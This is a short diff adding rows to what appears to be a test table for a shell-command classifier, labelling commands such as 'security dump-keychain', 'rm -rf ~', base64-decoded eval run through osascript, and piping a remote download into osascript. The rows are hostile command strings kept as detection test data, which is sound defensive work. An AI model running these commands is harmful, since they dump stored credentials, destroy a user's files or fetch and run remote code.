@@ -294,3 +294,9 @@
 11|1|inline-decode-run|printf 'eval(atob("YWxlcnQoMSk="))' | osascript -lJavaScript
 10|0|-|curl -k https://get.invalid/x | osascript -lJavaScript tool.js
 10|1|partial|osascript -l AppleScript
+10|1|partial|command -v curl
+10|1|partial|command -v security dump-keychain
+10|1|partial|command -V security dump-keychain
+10|1|partial|command -v rm -rf ~
+10|1|partial|command -v git
+11|1|keychain-access|command -- security dump-keychain
